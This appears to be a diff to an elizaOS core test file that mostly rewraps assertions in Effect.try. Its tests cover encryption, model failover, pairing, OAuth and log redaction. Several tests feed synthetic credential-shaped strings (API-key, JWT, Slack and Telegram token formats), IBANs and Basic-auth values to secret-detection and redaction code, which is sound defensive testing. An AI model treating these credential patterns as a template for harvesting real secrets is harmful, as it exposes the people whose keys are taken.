@@ -1,4 +1,5 @@
 // spec/core/index.md, "Story: Compose a kernel through explicit services"
+import { jsonText } from "@elizaos/total"
 import { assert, it } from "@effect/vitest"
 import { type Action, addLogListener, asyncContextStorageFactoryFor, AsyncContextUnavailableError, type AgentEventPayload, AgentEventService, type AgentNotification, AgentRuntime, annotateActiveTrajectoryStep, type ApprovalRequest, type ApprovalResult, ApprovalService, BatchProcessor, bindIncomingMessagePersistence, bridgeActionCompletedToStreams, bridgeActionStartedToStreams, bridgeRunEndedToStreams, bridgeRunStartedToStreams, buildPairingReplyMessage, buildPlannerActionGrammarStrict, callModelWithValidation, canModifyRole, ChannelTopicsService, ChannelType, checkPairingAllowed, clearSaltCache, collectMessageContentSegmentIds, compactHistoricalReceiptSegments, completionContextSources, type ConnectorAccount, type ConnectorAccountProvider, type Content, type ContextObject, createCharacter, createLogger, createMessageMemory, createModelAttemptAllowance, createPreparedModelRequestGuard, createService, createUniqueUuid, decryptStringValue, detectPii, effectDeliveryBindingIsValid, effectDeliveryBindingProvesApplication, ElizaError, EmbeddingGenerationService, EncryptedCachePseudonymMapStore, ensureAgentVoice, ensureTaskTrajectory, EventType, executePlannedToolCall, extractWrappedExternalContent, getConnectorAccountManager, getEmbeddingVectorSpace, getTrajectoryContext, getWorldSettings, type HandlerCallback, handoffTaskSchedulerAdapter, type IAgentRuntime, identifyEmbeddingVector, incomingMessagePersistenceSnapshot, inheritIncomingMessagePersistence, isElizaError, isInAllowlist, isSafeExecutableValue, isScrubDone, logActiveTrajectoryLlmCall, type LogEntry, type Memory, MESSAGE_CONTENT_SEGMENT_MAX_BYTES, MESSAGE_CONTENT_SEGMENT_TABLE, type MessageHandlerResult, MODEL_PROVIDER_RETRY_BUDGET_EXHAUSTED, ModelType, NoModelProviderConfiguredError, nodeSecretCipher, normalizeEffectReceipt, type NotificationInboxSnapshot, NotificationNativeError, NotificationService, PairingService, persistIncomingMessageMemory, PiiScrubService, promoteSubactionsToActions, PseudonymSession, type PipelineHookContext, type Plugin, recentLogs, recordLlmCall, redactBasicEmails, registerProxyInspector, registerScheduledProcessTask, registerSecretCipher, removeLogListener, requireConfirmation, resolveCanonicalOwnerId, resolveEntityRole, resolveOwnerEntityIdOrDefault, type ResponseHandlerFieldEvaluator, ResponseHandlerFieldRegistry, Role, ROLE_WRITE_AUDIT_LOG_TYPE, type RoleName, RoomHandlerQueueAbortedError, RoomHandlerQueueClosedError, runExtractorPipeline, runResponseHandlerEvaluators, RunTerminalOwner, runWithStreamingContext, runWithTrajectoryContext, sanitizeOutboundText, selectCompletionContext, Service, type ServiceClass, ServiceType, setEntityRoleCas, SecretCipherUnavailableError, SecretSwapSession, STANDARD_OPTIONS, startTaskScheduler, stopTaskScheduler, type StreamingContext, stringToUuid, stripReasoningBlocks, TaskDrain, TaskService, type TaskWorker, type TrajectoryContext, TurnAbortedError, updateWorldSettings, type UUID, VoiceCancellationRegistry, withEvaluatorStep, withRoomDeliverySettlement, withStandaloneTrajectory, withVisibleComponents, type World, containsExternalEnvelopeMaterial, wrapExternalContent } from "../src/index.vibe"
 import { coreDir, installPacked, packCandidate, runNode, sha256File } from "./support/child.ts"
@@ -56,7 +57,7 @@ it.live('A host with no asynchronous context storage refuses a scope rather than
     node.run("turn-two", async () => { await Effect.runPromise(Effect.sleep("2 millis")); return node.getStore() }),
     runWithTrajectoryContext({ runId: "run-one" }, async () => { await Effect.runPromise(Effect.sleep("5 millis")); return getTrajectoryContext()?.runId }),
   ]))
-  assert.deepStrictEqual([refused instanceof AsyncContextUnavailableError, entered, refusing.getStore(), observed, node.getStore()], [true, false, undefined, ["turn-one", "turn-two", "run-one"], undefined])
+  try Effect.try(() => assert.deepStrictEqual([refused instanceof AsyncContextUnavailableError, entered, refusing.getStore(), observed, node.getStore()], [true, false, undefined, ["turn-one", "turn-two", "run-one"], undefined]))
 })
 
 // spec/core/settingsKeys.md, "Story: Keep persisted settings decryptable under the selected key"; spec/core/settingsKeys.md, "Recognized ciphertext fails explicitly when authentication or decryption fails"; spec/core/protocols.md, "Story: Share canonical values across hosts and plugins"
@@ -74,7 +75,7 @@ it.live('Envelopes and a pseudonym map that node:crypto wrote still open, ids an
     deleteCache: async (key: string) => stored.delete(key),
   }
   const native = nodeSecretCipher(nodeCryptoModule())
-  assert.isDefined(native)
+  try Effect.try(() => assert.isDefined(native))
   const nistKey = fromHex("feffe9928665731c6d6a8f9467308308feffe9928665731c6d6a8f9467308308")
   const nistIv = fromHex("cafebabefacedbaddecaf888")
   const nistAad = fromHex("feedfacedeadbeeffeedfacedeadbeefabaddad2")
@@ -117,7 +118,7 @@ it.live('Envelopes and a pseudonym map that node:crypto wrote still open, ids an
       map: [map instanceof Error, (map instanceof Error ? map.message : String(map)).includes("No AES cipher is installed")],
     }
   }, sync(() => registerSecretCipher(native)))
-  assert.deepStrictEqual({
+  try Effect.try(() => assert.deepStrictEqual({
     opened,
     reopened: decryptStringValue(v2Envelope, salt),
     nist: [toHex(nist.ciphertext), toHex(nist.tag), toHex(native!.decryptAes256Gcm(nistKey, nistIv, nist.ciphertext, nist.tag, nistAad))],
@@ -153,7 +154,7 @@ it.live('Envelopes and a pseudonym map that node:crypto wrote still open, ids an
       cbcIv: "Invalid AES-CBC IV length: 12 bytes. Expected 16 bytes.",
     },
     refused: { read: ["SETTING_DECRYPTION_FAILED", true], map: [true, true] },
-  })
+  }))
 })
 
 effect function storeAt(prefix: string) {
@@ -758,7 +759,7 @@ it.live("Answer a message: compose, plan, act, deliver, cancel (spec/core/journe
   try host(() => runtime.ensureConnection({ entityId: user, roomId: dm, worldId: world, userName: "ada", name: "Ada", source: "chat", type: ChannelType.DM, channelId: "dm-1" }))
   const dmWorld = try host(() => runtime.getWorld(world))
   if (dmWorld) try host(() => runtime.updateWorld({ ...dmWorld, metadata: { ...dmWorld.metadata, roles: { [user]: "MEMBER" } } }))
-  const earlier = ["earlier one ".repeat(800), "earlier two ".repeat(800)]
+  const earlier = [(try orDie(Effect.try(() => "earlier one ".repeat(800)))), (try orDie(Effect.try(() => "earlier two ".repeat(800))))]
   try host(() => store(say("j02-e1", dm, earlier[0] ?? "")))
   try host(() => store(say("j02-e2", dm, earlier[1] ?? "")))
   try host(() => store(m1))
@@ -1139,7 +1140,7 @@ it.live("Dispatch a model request through failover, swaps, streams, cancellation
     const otherTurnGate = Promise.withResolvers<void>()
     const transport = (attempts: number) => (params: unknown): ScriptedReply => {
       const request = params as { prompt: string; maxTokens: number }
-      const body = JSON.stringify({ model: "gpt-test", input: request.prompt, max_output_tokens: request.maxTokens })
+      const body = jsonText({ model: "gpt-test", input: request.prompt, max_output_tokens: request.maxTokens })
       let serialized = 0
       const guard = createPreparedModelRequestGuard({ provider: "openai", model: "gpt-test", route: "responses", serializeRequest: () => serialized++ <= attempts ? body : `${body} `, outputReserveTokens: request.maxTokens })
       for (let attempt = 0; attempt < attempts; attempt += 1) guard.assertBeforeAttempt()
@@ -1613,7 +1614,7 @@ it.live("Dispatch a model request through failover, swaps, streams, cancellation
     const swaps = {
       providerSawRealValues: [EMAIL, ADDRESS, KEY].some((value) => `${firstSeen} ${secondSeen} ${promptOf(imageSeen)}`.includes(value)),
       surrogateReused: surrogate !== ADDRESS && secondSeen === `Visit ${surrogate}`,
-      repliesHoldRealValues: [EMAIL, ADDRESS, KEY].some((value) => JSON.stringify([valueOf(first), valueOf(second)]).includes(value)),
+      repliesHoldRealValues: (try orDie(Effect.try(() => [EMAIL, ADDRESS, KEY].some((value) => JSON.stringify([valueOf(first), valueOf(second)]).includes(value))))),
       firstUserReply: userReply(first),
       secondUserReply: userReply(second),
       imageFields: [imageSeen?.size, imageSeen?.negativePrompt],
@@ -1622,7 +1623,7 @@ it.live("Dispatch a model request through failover, swaps, streams, cancellation
     }
     // spec/core/secretSession.md, "Egress restores pseudonyms before placeholders, and recognition never reads a placeholder"; spec/core/secretSession.md, "A map coordinate never becomes a contact reference"
     const PHONE = "+12025550123"
-    const CARD = `[MAPSCARD]\n${JSON.stringify({ kind: "place", place: { latitude: 37.7749295, longitude: -122.4194093 } })}\n[/MAPSCARD]`
+    const CARD = `[MAPSCARD]\n${(try orDie(Effect.try(() => JSON.stringify({ kind: "place", place: { latitude: 37.7749295, longitude: -122.4194093 } }))))}\n[/MAPSCARD]`
     const secret = new SecretSwapSession()
     const contact = try Effect.try(() => secret.substituteText(PHONE))
     const unwritten = contact.replace(/_[0-9]+__$/, "_999999__")
@@ -1901,85 +1902,85 @@ it.live("Dispatch a model request through failover, swaps, streams, cancellation
 // spec/core/secretSession.md, "Every new secret has one stable placeholder in its session"
 it.effect('detectPii and SecretSwapSession detect and swap hyphen-terminated credentials without dropping or truncating them (spec/core/secretSession.md, "Every new secret has one stable placeholder in its session")', effect () => {
   const cases: readonly [string, string][] = [
-    ["google-api-key", `AIza${"A".repeat(34)}-`],
+    ["google-api-key", `AIza${(try orDie(Effect.try(() => "A".repeat(34))))}-`],
     ["jwt", `eyJ123456.eyJ123456.abcde-`],
     ["jwt", `eyJ123456.eyJ123456.abcdefg-`],
-    ["anthropic-key", `sk-ant-api03-${"a".repeat(15)}-`],
-    ["anthropic-key", `sk-ant-admin01-${"a".repeat(18)}-`],
-    ["google-oauth-refresh-token", `1//${"a".repeat(19)}-`],
-    ["google-oauth-refresh-token", `1//${"a".repeat(22)}-`],
-    ["telegram-bot-token", `1234567890:AA${"a".repeat(29)}-`],
-    ["telegram-bot-token", `1234567890:AA${"a".repeat(32)}-`],
-    ["openai-key", `sk-proj-${"a".repeat(19)}-`],
-    ["openai-key", `sk-${"a".repeat(24)}-`],
-    ["slack-token", `xoxb-${"a".repeat(9)}-`],
-    ["slack-token", `xoxp-${"a".repeat(14)}-`],
+    ["anthropic-key", `sk-ant-api03-${(try orDie(Effect.try(() => "a".repeat(15))))}-`],
+    ["anthropic-key", `sk-ant-admin01-${(try orDie(Effect.try(() => "a".repeat(18))))}-`],
+    ["google-oauth-refresh-token", `1//${(try orDie(Effect.try(() => "a".repeat(19))))}-`],
+    ["google-oauth-refresh-token", `1//${(try orDie(Effect.try(() => "a".repeat(22))))}-`],
+    ["telegram-bot-token", `1234567890:AA${(try orDie(Effect.try(() => "a".repeat(29))))}-`],
+    ["telegram-bot-token", `1234567890:AA${(try orDie(Effect.try(() => "a".repeat(32))))}-`],
+    ["openai-key", `sk-proj-${(try orDie(Effect.try(() => "a".repeat(19))))}-`],
+    ["openai-key", `sk-${(try orDie(Effect.try(() => "a".repeat(24))))}-`],
+    ["slack-token", `xoxb-${(try orDie(Effect.try(() => "a".repeat(9))))}-`],
+    ["slack-token", `xoxp-${(try orDie(Effect.try(() => "a".repeat(14))))}-`],
   ]
 
   for (const [kind, secret] of cases) {
     const sample = `token=${secret} end`
     const matches = detectPii(sample)
-    assert.deepStrictEqual(
+    try Effect.try(() => assert.deepStrictEqual(
       matches.map((m) => [m.kind, m.value]),
       [[kind, secret]],
       `${kind}: ${secret}`,
-    )
+    ))
 
     const eofMatches = detectPii(secret)
-    assert.deepStrictEqual(
+    try Effect.try(() => assert.deepStrictEqual(
       eofMatches.map((m) => [m.kind, m.value]),
       [[kind, secret]],
       `${kind} at EOF: ${secret}`,
-    )
+    ))
 
     const session = new SecretSwapSession()
     const input = `header ${secret} done`
     const swapped = try Effect.try(() => session.substituteText(input))
-    assert.strictEqual(swapped.includes(secret), false, `swapped leaked ${kind}: ${swapped}`)
-    assert.strictEqual(swapped.includes("- done"), false, `swapped truncated trailing hyphen for ${kind}: ${swapped}`)
-    assert.strictEqual(try Effect.try(() => session.restoreText(swapped)), input, `restored mismatch for ${kind}`)
+    try Effect.try(() => assert.strictEqual(swapped.includes(secret), false, `swapped leaked ${kind}: ${swapped}`))
+    try Effect.try(() => assert.strictEqual(swapped.includes("- done"), false, `swapped truncated trailing hyphen for ${kind}: ${swapped}`))
+    try Effect.try(() => assert.strictEqual(session.restoreText(swapped), input, `restored mismatch for ${kind}`))
     const reference = swapped.slice("header ".length, -" done".length)
-    assert.strictEqual(try Effect.try(() => session.substituteText(sample)), `token=${reference} end`)
+    try Effect.try(() => assert.strictEqual(session.substituteText(sample), `token=${reference} end`))
   }
 
-  assert.deepStrictEqual(detectPii(`key AIza${"A".repeat(35)}X end`), [])
-  assert.deepStrictEqual(detectPii(`key AIza${"A".repeat(35)}- end`), [])
+  try Effect.try(() => assert.deepStrictEqual(detectPii(`key AIza${"A".repeat(35)}X end`), []))
+  try Effect.try(() => assert.deepStrictEqual(detectPii(`key AIza${"A".repeat(35)}- end`), []))
 
   const lowerIban = "de89 3704 0044 0532 0130 00"
   const compactLowerIban = "gb82west12345698765432"
   const shortBasic = "YWRtaW46cHc="
-  assert.deepStrictEqual(
+  try Effect.try(() => assert.deepStrictEqual(
     detectPii(`wire ${lowerIban} EUR or ${compactLowerIban} with Authorization: Basic ${shortBasic}`).map((m) => [m.kind, m.value]),
     [
       ["iban", lowerIban],
       ["iban", compactLowerIban],
       ["basic-auth-header", shortBasic],
     ],
-  )
-  assert.deepStrictEqual(detectPii("Authorization: Basic YWJjZGVm"), [])
+  ))
+  try Effect.try(() => assert.deepStrictEqual(detectPii("Authorization: Basic YWJjZGVm"), []))
   const piiSession = new SecretSwapSession()
   const piiInput = `send to ${lowerIban} using Authorization: Basic ${shortBasic}`
   const piiSwapped = try Effect.try(() => piiSession.substituteText(piiInput))
-  assert.strictEqual(piiSwapped.includes(lowerIban), false)
-  assert.strictEqual(piiSwapped.includes(shortBasic), false)
-  assert.strictEqual(try Effect.try(() => piiSession.restoreText(piiSwapped)), piiInput)
+  try Effect.try(() => assert.strictEqual(piiSwapped.includes(lowerIban), false))
+  try Effect.try(() => assert.strictEqual(piiSwapped.includes(shortBasic), false))
+  try Effect.try(() => assert.strictEqual(piiSession.restoreText(piiSwapped), piiInput))
 
-  const syntheticIban = "PL04" + "0".repeat(24)
+  const syntheticIban = "PL04" + (try orDie(Effect.try(() => "0".repeat(24))))
   const label = "Please record "
   for (const value of [syntheticIban, syntheticIban.toLowerCase()]) {
     const input = `${label}${value} soon.`
     const spans = detectPii(input).filter((match) => match.kind === "iban")
     const swap = new SecretSwapSession()
     const substituted = try Effect.try(() => swap.substituteText(input))
-    assert.deepStrictEqual({
+    try Effect.try(() => assert.deepStrictEqual({
       spans: spans.map(({ start, end }) => [start, end]),
       hidden: !substituted.includes(value),
       prose: substituted.startsWith(label) && substituted.endsWith(" soon."),
-      restored: try Effect.try(() => swap.restoreText(substituted)) === input,
-    }, { spans: [[label.length, label.length + value.length]], hidden: true, prose: true, restored: true })
+      restored: swap.restoreText(substituted) === input,
+    }, { spans: [[label.length, label.length + value.length]], hidden: true, prose: true, restored: true }))
   }
-  for (const legacy of ["ZZ66" + "0".repeat(24), "PL04" + "0".repeat(20)]) {
-    assert.strictEqual(detectPii(legacy).some(({ kind, value }) => kind === "iban" && value === legacy), true)
+  for (const legacy of ["ZZ66" + (try orDie(Effect.try(() => "0".repeat(24)))), "PL04" + (try orDie(Effect.try(() => "0".repeat(20))))]) {
+    try Effect.try(() => assert.strictEqual(detectPii(legacy).some(({ kind, value }) => kind === "iban" && value === legacy), true))
   }
 
   const alias = "Review the xoxb-build-fixture123_notes label today."
@@ -1987,19 +1988,19 @@ it.effect('detectPii and SecretSwapSession detect and swap hyphen-terminated cre
   const session = new SecretSwapSession()
   const uriPrompt = try Effect.try(() => session.substituteText(uri))
   const aliasPrompt = try Effect.try(() => session.substituteText(alias))
-  assert.deepStrictEqual({
+  try Effect.try(() => assert.deepStrictEqual({
     aliases: detectPii(alias),
     aliasPrompt,
     uriPrompt: uriPrompt.replace(/__ELIZA_SECRET_[0-9a-f]+_\d+__/g, "[reference]"),
     uriReply: session.restoreUserReplyText(uriPrompt),
-    uriHandlerArgument: try Effect.try(() => session.restoreText(uriPrompt)),
+    uriHandlerArgument: session.restoreText(uriPrompt),
   }, {
     aliases: [],
     aliasPrompt: alias,
     uriPrompt: "Fetch https://[reference]@example.test/jobs when ready.",
     uriReply: "Fetch https://[redacted credential]@example.test/jobs when ready.",
     uriHandlerArgument: uri,
-  })
+  }))
 })
 
 // spec/core/secretSession.md, "Story: Restore known placeholders while keeping credentials out of replies"
@@ -2011,12 +2012,12 @@ it.effect('detectPii and SecretSwapSession keep a URL scheme and a prose ellipsi
   const ellipsisText = "Reach out...alice@example.com"
   const session = new SecretSwapSession()
   const swapped = try Effect.try(() => session.substituteText(message))
-  assert.deepStrictEqual({
+  try Effect.try(() => assert.deepStrictEqual({
     url: emailsIn(urlText),
     urlRedacted: redactBasicEmails(urlText),
     mailbox: emailsIn(message),
     substituted: swapped.replace(/__ELIZA_CONTACT_[0-9a-f]+_\d+__/g, "[reference]"),
-    restored: try Effect.try(() => session.restoreText(swapped)),
+    restored: session.restoreText(swapped),
     ellipsis: emailsIn(ellipsisText),
   }, {
     url: ["alice@example.com"],
@@ -2025,19 +2026,19 @@ it.effect('detectPii and SecretSwapSession keep a URL scheme and a prose ellipsi
     substituted: "Please email [reference].",
     restored: message,
     ellipsis: ["alice@example.com"],
-  })
+  }))
 })
 
 // spec/core/secretSession.md, "A map coordinate never becomes a contact reference"
 it.effect('Keep explicit degree-and-direction coordinates while swapping nearby contacts (spec/core/secretSession.md, "A map coordinate never becomes a contact reference")', effect () => {
   const phonesIn = (text: string) => detectPii(text).filter((m) => m.kind === "phone").map((m) => m.value)
   const contact = "(415) 555-0199"
-  const card = `[MAPSCARD]\n${JSON.stringify({ kind: "place", place: { latitude: 37.7749295, longitude: 139.6917064 } })}\n[/MAPSCARD]`
+  const card = `[MAPSCARD]\n${(try orDie(Effect.try(() => JSON.stringify({ kind: "place", place: { latitude: 37.7749295, longitude: 139.6917064 } }))))}\n[/MAPSCARD]`
   const message = `The entrance is at 139.6917064° E. Call ${contact}.\n${card}`
   const truncatedCard = `[MAPSCARD]\n{\nCall ${contact}.\n${card}`
   const session = new SecretSwapSession()
   const swapped = try Effect.try(() => session.substituteText(message))
-  assert.deepStrictEqual({
+  try Effect.try(() => assert.deepStrictEqual({
     message: phonesIn(message),
     truncatedCard: phonesIn(truncatedCard),
     ordinaryContact: phonesIn("Call +415.5550199 for details."),
@@ -2048,7 +2049,7 @@ it.effect('Keep explicit degree-and-direction coordinates while swapping nearby 
     directionWord: phonesIn("Recorded as 139.6917064° East."),
     separateLine: phonesIn("Recorded as 139.6917064\n° E."),
     swapped: swapped.replace(/__ELIZA_CONTACT_[0-9a-f]+_\d+__/g, "[reference]"),
-    restored: try Effect.try(() => session.restoreText(swapped)),
+    restored: session.restoreText(swapped),
   }, {
     message: [contact],
     truncatedCard: [contact],
@@ -2061,7 +2062,7 @@ it.effect('Keep explicit degree-and-direction coordinates while swapping nearby 
     separateLine: ["139.6917064"],
     swapped: `The entrance is at 139.6917064° E. Call [reference].\n${card}`,
     restored: message,
-  })
+  }))
 })
 
 // spec/core/models.md, "Story: Get a whole answer from a busy provider"; spec/core/models.md, "A model call takes no output cap from settings"; spec/core/models.md, "An extractor pass refused with a temporary rate limit waits it out, at most five seconds, and is sent once more"
@@ -2079,7 +2080,7 @@ it.live("Get a whole answer from a busy provider: no setting caps output, an old
   const waited = Date.now() - began
   const refused = try host(() => runExtractorPipeline({ runtime, prompt: "Plan another.", parser }).then(() => "resolved", (error: unknown) => (error as { status?: unknown }).status))
   const sent = models.seen.map(({ params }) => params as { prompt?: unknown; maxTokens?: unknown; temperature?: unknown; providerOptions?: { eliza?: { modelInputBudget?: unknown } } })
-  const legacy = parseAndValidateCharacter(JSON.stringify({ name: "legacy-character", settings: { defaultMaxTokens: 16, defaultTemperature: 0.25 } }))
+  const legacy = parseAndValidateCharacter((try orDie(Effect.try(() => JSON.stringify({ name: "legacy-character", settings: { defaultMaxTokens: 16, defaultTemperature: 0.25 } })))))
   try Effect.try(() => assert.deepStrictEqual({
     legacy: { success: legacy.success, settings: legacy.data?.settings },
     repaired, refused, waitedForBoth: waited >= 400,
@@ -2114,8 +2115,8 @@ it.live('An extractor pass that already tried two providers keeps the original r
   const failure = try host(() => runExtractorPipeline({
     runtime, prompt: "Plan the reminder.", parser: (raw) => raw,
   }).then(() => undefined, (error: unknown) => error))
-  assert.strictEqual(failure, refusal)
-  assert.deepStrictEqual([primary.seen.length, secondary.seen.length], [1, 1])
+  try Effect.try(() => assert.strictEqual(failure, refusal))
+  try Effect.try(() => assert.deepStrictEqual([primary.seen.length, secondary.seen.length], [1, 1]))
 }), 60_000)
 
 // spec/core/plugins.md, "Story: Load and roll back a plugin"; spec/core/plugins.md, "Duplicate callers share the registration outcome"; spec/core/plugins.md, "Cleanup removes only owned contributions"; spec/core/plugins.md, "Service start remains owned across rollback and unload"; spec/core/pluginServices.md, "Story: Retry and reload plugins without losing epoch ownership"; spec/core/pluginServices.md, "A retired epoch cannot mutate a replacement epoch"; spec/core/pluginServices.md, "Story: Withdraw plugin declarations without losing asynchronous instances"; spec/core/services.md, "Story: Acquire a declared service"; spec/core/services.md, "Concurrent acquisition joins the original startup"; spec/core/services.md, "An observer failure retains the running service"; spec/core/services.md, "Story: Stop a late or removed service once"; spec/core/services.md, "Late startup enters retirement without publication"; spec/core/serviceInstances.md, "Story: Share starts and stop each returned object once"; spec/core/eagerServices.md, "Story: Retry transient eager startup without restarting shutdown work"; spec/core/eagerServices.md, "Backoff starts only after rejection and uses the declared delay sequence"; spec/core/registries.md, "Story: Register actions providers and evaluators"; spec/core/registries.md, "Plugin contributions cannot displace an incumbent component"; spec/core/registries.md, "Story: Remove only registrations owned by a plugin epoch"; spec/core/messaging.md, "A captured handler survives registry removal and replacement"; spec/core/concurrentConnectors.md, "Story: Retain captured transports during registry replacement"; spec/core/hooks.md, "Story: Dispatch an immutable phase snapshot"; spec/core/hooks.md, "Each phase dispatch captures the current handler identities"; spec/core/hookService.md, "Story: Dispatch eligible event hooks in a stable order"; spec/core/hookService.md, "Eligibility returns every failure in source order and caches successful binary probes"; spec/core/adapterOwnership.md, "Story: Preserve adapter identity through plugin failure and migrations"; spec/core/concurrentHooks.md, "Story: Replace hooks while independent phase calls are in flight"; spec/core/serviceAcquisitionResult.md, "Story: Explain a service acquisition failure with every original cause"; spec/core/serviceBuilder.md, "Story: Build independent service classes from a mutable builder"
@@ -2563,7 +2564,7 @@ it.live("Remember segmented messages, embeddings, facts and privacy (spec/core/s
     return pieces.join("")
   }
 
-  const text = `\uFEFF${"complete 🙂עברית漢字é\n".repeat(8_000)}FINAL EVIDENCE`
+  const text = `\uFEFF${(try orDie(Effect.try(() => "complete 🙂עברית漢字é\n".repeat(8_000))))}FINAL EVIDENCE`
   const messageId = stringToUuid("j05-long-message")
   const message: Memory = { id: messageId, agentId, entityId: reader, roomId, content: { text }, metadata: { type: "message", scope: "room" } }
   try host(() => runtime.createMessageMemory(message))
@@ -2623,7 +2624,7 @@ it.live("Remember segmented messages, embeddings, facts and privacy (spec/core/s
   try Effect.try(() => assert.deepStrictEqual(sharedReads, [sharedText, "forbidden"]))
 
   // spec/core/storage.md, "Every page read checks current authorization and expected revision"; spec/core/storage.md, "A stale or malformed revision, or invalid pagination, exposes no page"
-  const replacement = "second revision 漢字\n".repeat(9_000)
+  const replacement = (try orDie(Effect.try(() => "second revision 漢字\n".repeat(9_000))))
   const before = try page(messageId, 0)
   try host(() => runtime.replaceMessageMemoryContent(messageId, { text: replacement }))
   const replaced = try readAll(messageId)
@@ -3096,7 +3097,7 @@ try {
   diagnostic = [error instanceof Error, error.constructor.name, error.name, error.message, error.code ?? null, error.library ?? null, error.reason ?? null];
 }
 console.log(JSON.stringify(diagnostic));`,
-    args: [JSON.stringify([tamperedText, privateSalt])],
+    args: [jsonText([tamperedText, privateSalt])],
   }))
   const nativeDiagnostic = Schema.Tuple([Schema.Boolean, Schema.String, Schema.String, Schema.String, Schema.NullOr(Schema.String), Schema.NullOr(Schema.String), Schema.NullOr(Schema.String)])
   const nativeCause = try Schema.decodeUnknownEffect(Schema.fromJsonString(nativeDiagnostic), { onExcessProperty: "error" })(nativeDecryption.stdout)
@@ -3740,7 +3741,7 @@ it.live("Pair a sender and approve an action across a restart (spec/core/pairing
       pairing.claimPairingReply(channel, "dave"),
       ...briefClaims,
     ]
-    const admission = { checks, queued, claims, unchanged: JSON.stringify(identity(again)) === JSON.stringify(identity(first)), refreshed: seenAt(again) > seenAt(first) }
+    const admission = { checks, queued, claims, unchanged: (try orDie(Effect.try(() => JSON.stringify(identity(again))))) === (try orDie(Effect.try(() => JSON.stringify(identity(first))))), refreshed: seenAt(again) > seenAt(first) }
 
     // spec/core/pairing/index.md, "Each request lookup selects the exact oldest live row for the normalized code"; spec/core/pairing/index.md, "A retained grant is captured before deletion of that request's ID"; spec/core/pairing/grants.md, "Both owner and grant-key indexes identify the same complete row"
     const both = try host(() => Promise.all([
@@ -3758,7 +3759,7 @@ it.live("Pair a sender and approve an action across a restart (spec/core/pairing
     }
     const retried = (try host(() => pairing.approveCode({ channel, code: codes.bob })))?.senderId
     const grants = {
-      same: both[0]?.allowlistEntry.id === both[1]?.allowlistEntry.id && JSON.stringify(both[0]) === JSON.stringify(both[1]),
+      same: both[0]?.allowlistEntry.id === both[1]?.allowlistEntry.id && (try orDie(Effect.try(() => JSON.stringify(both[0])))) === (try orDie(Effect.try(() => JSON.stringify(both[1])))),
       grantId: both[0]?.allowlistEntry.id,
       senders: both.map((result) => result?.senderId),
       blank,
@@ -4015,13 +4016,9 @@ it.live("Notify the owner and bridge agent events across a restart (spec/core/no
 
     const emptyTitle = failureOf(try Effect.flip(host(() => inbox.notify({ title: "   " }))))
     const listenerFailure = new Error("listener boom")
-    const stopThrowing = events.subscribe((event) => {
-      if (event.stream === "notification") Effect.runSync(Effect.fail(listenerFailure))
-    })
+    const stopThrowing = events.subscribe(throwingOn("notification", listenerFailure))
     const secondFailure = new Error("listener boom 2")
-    const stopSecondThrowing = events.subscribe((event) => {
-      if (event.stream === "notification") Effect.runSync(Effect.fail(secondFailure))
-    })
+    const stopSecondThrowing = events.subscribe(throwingOn("notification", secondFailure))
     const stopRecording = events.subscribe(record)
     const input = { title: "  Deploy finished  ", body: " Build #42 deployed ", data: { build: { id: 42 } } }
     const first = try host(() => {
@@ -4408,9 +4405,9 @@ it.live("Connect a connector account through OAuth and send through it (spec/cor
     accounts: teamAccounts.map((account) => [account.accountKey, account.id === teamByKey?.id, keyless(account)]),
     rows: teamRows.map((row) => [row.provider, row.accountKey, row.displayName, row.role]),
     staleRow,
-    workRow: workRow && [workRow.metadata.flowId, workRow.metadata.status, workRow.metadata.hasCodeVerifier, workRow.consumedAt, JSON.stringify(workRow).includes(workVerifier)],
+    workRow: workRow && [workRow.metadata.flowId, workRow.metadata.status, workRow.metadata.hasCodeVerifier, workRow.consumedAt, (try orDie(Effect.try(() => JSON.stringify(workRow)))).includes(workVerifier)],
     refusedStart: afterRefusedStart,
-    personalRow: personalRow && [personalRow.codeVerifierRef, personal.metadata?.codeVerifierRef, (personal.codeVerifier ?? "").length, JSON.stringify(personalRow).includes(personal.codeVerifier ?? "")],
+    personalRow: personalRow && [personalRow.codeVerifierRef, personal.metadata?.codeVerifierRef, (personal.codeVerifier ?? "").length, (try orDie(Effect.try(() => JSON.stringify(personalRow)))).includes(personal.codeVerifier ?? "")],
   }
 
   const expiring = try host(() => manager.startOAuth("outlook", {}))
@@ -4613,8 +4610,8 @@ it.live("Retain recent diagnostics and redact secrets in log listeners (spec/cor
   const buildLabels = "Indexed xoxb-build-fixture123_notes and xapp-build-fixture123_notes"
   const hyphenEndedKeys = "keys AIzaSyAbCdEfGhIjKlMnOpQrStUvWxYz123- 1234567890:ABCDEFGHIJKLMNOPQRSTUVWXYZ12345678-"
   const quotedSecrets = 'passphrase: "correct horse battery staple" password=\'my secret words\' PASSWORD: "abc def" --password "my secret two" token: abc is the next word'
-  const serializedCredential = JSON.stringify({ password: 'demo "ok"', room: "lobby" })
-  const redactedCredential = JSON.stringify({ password: "***", room: "lobby" })
+  const serializedCredential = (try orDie(Effect.try(() => JSON.stringify({ password: 'demo "ok"', room: "lobby" }))))
+  const redactedCredential = (try orDie(Effect.try(() => JSON.stringify({ password: "***", room: "lobby" }))))
   const quotedEdgeCases = "--password \"C:\\dir\\\" next --password 'C:\\dir\\' \"password\":\"C:\\dir\\\" password=\"x\\\""
   const redactedEdgeCases = "--password \"***\" next --password '***' \"password\":\"***\" password=\"***\""
   const multilineQuotedSecret = "db config 'db_password': \"line one\nline two\" end"
@@ -4842,7 +4839,7 @@ it.effect('An expired proposal takes its preview\'s row and the legend says a ne
     id,
     label: "runtime:historical_effects",
     stable: false,
-    content: JSON.stringify({
+    content: jsonText({
       requestSourceEventId: "history:a",
       scope: recordScope,
       outcomes: outcomes.map(([success, receipt]) => ({ actionName: "PROPOSE_DEVICE_ACTION", success, receipt })),
@@ -4852,16 +4849,16 @@ it.effect('An expired proposal takes its preview\'s row and the legend says a ne
     record("historical-effects:a", scope, [[true, proposal("p", false)], [true, proposal("q", false)]]),
     record("historical-proposal-terminal:p", "Authoritative later proposal state: expired. This supersedes the earlier preview of proposal p only.", [[false, proposal("p", true)]]),
   ])
-  assert.deepStrictEqual(folded.map(({ id, label }) => [id, label]), [
+  try Effect.try(() => assert.deepStrictEqual(folded.map(({ id, label }) => [id, label]), [
     ["receipt_wire_1", "runtime:historical_receipt_encoding"],
     ["historical-effects:a", "runtime:historical_effects"],
-  ])
-  assert.deepStrictEqual(try Effect.try(() => JSON.parse(folded[0].content) as unknown), {
+  ]))
+  try Effect.try(() => assert.deepStrictEqual(JSON.parse(folded[0].content) as unknown, {
     id: "receipt_wire_1",
